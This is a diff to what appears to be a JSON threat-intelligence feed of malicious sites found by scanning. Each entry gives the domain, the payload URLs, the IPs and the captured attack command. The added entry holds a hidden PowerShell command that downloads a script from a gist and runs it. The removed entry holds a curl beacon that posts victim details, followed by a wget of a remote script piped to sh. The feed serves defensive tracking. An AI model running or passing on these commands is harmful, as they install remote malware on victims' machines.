@@ -1,5 +1,30 @@
 [
   {
+    "UrlDomain": "www.pcupdate.click",
+    "DeliveryUrl": [
+      "gist.githubusercontent.com"
+    ],
+    "PayloadUrl": [
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1",
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoo"
+    ],
+    "IP": [
+      "216.198.79.1"
+    ],
+    "Related": [
+      {
+        "Value": "usercontent.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell -ExecutionPolicy Bypass -w hidden -c \\\"IEX (New-Object Net.WebClient).DownloadString('https://gist[.]githubusercontent[.]com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1')\\\"\",",
+    "ResolvedDownloadUrl": [
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1"
+    ],
+    "ReportId": "cmxddxjeh000m0omllww979nt",
+    "ScannedAt": "2026-12-07T14:48:07.094000+00:00"
+  },
+  {
     "UrlDomain": "www.biletfit.com",
     "DeliveryUrl": [
       "woodland-furniture.com"
@@ -9467,31 +9492,5 @@
     ],
     "ReportId": "cmwz4gsnv0iq30omlwd650f6z",
     "ScannedAt": "2026-11-27T15:14:22.926000+00:00"
-  },
-  {
-    "UrlDomain": "staging.smilesbydelivery.com",
-    "DeliveryUrl": [
-      "browse-login.info",
-      "script.google.com",
-      "script-six-tawny.vercel.app",
-      "2fstaging.smilesbydelivery.com"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "64.23.183.142"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=450523a1-8869-470a-a865-c3ecd451a7a4&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fstaging[.]smilesbydelivery[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-27T14%3A33%3A10.700Z&lastShellAt=2026-11-27T14%3A33%3A10.700Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmwz31kbe0igo0oml2iq6jdj3",
-    "ScannedAt": "2026-11-27T14:34:32.668000+00:00"
   }
 ]
